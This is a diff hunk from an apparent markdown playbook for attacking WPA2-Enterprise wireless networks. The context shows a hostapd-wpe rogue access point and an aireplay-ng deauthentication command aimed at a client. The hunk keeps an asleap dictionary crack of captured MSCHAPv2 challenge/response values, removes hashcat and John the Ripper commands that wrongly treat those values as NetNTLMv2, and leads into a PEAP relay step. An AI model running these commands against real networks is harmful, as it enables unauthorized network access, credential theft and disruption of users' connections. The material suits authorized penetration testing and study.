@@ -104,23 +104,12 @@ sudo hostapd-wpe /etc/hostapd-wpe/hostapd-wpe.conf
 sudo aireplay-ng --deauth 1 -a <LEGIT_BSSID> -c <CLIENT_MAC> <mon-iface>
 ```
 
-## Step 4A — Offline crack (MSCHAPv2 → NetNTLM)
+## Step 4A — Offline crack (MSCHAPv2)
 
 ```bash
 # asleap: fast MSCHAPv2 cracker against dictionary
 asleap -C <challenge_hex> -R <response_hex> \
     -W /usr/share/wordlists/rockyou.txt
-
-# hashcat: convert to netntlmv2 format then crack with -m 5600
-# Format: username::::response:challenge  (NetNTLMv2 hashcat style)
-echo "DOMAIN\\username::::${response_hex}:${challenge_hex}" \
-    > /tmp/ntlm.hash
-hashcat -m 5600 /tmp/ntlm.hash /usr/share/wordlists/rockyou.txt \
-    --rules-file /usr/share/hashcat/rules/best64.rule
-
-# john the ripper alternative
-john --format=netntlmv2 --wordlist=/usr/share/wordlists/rockyou.txt \
-    /tmp/ntlm.hash
 ```
 
 ## Step 4B — PEAP relay (network access without cracking)
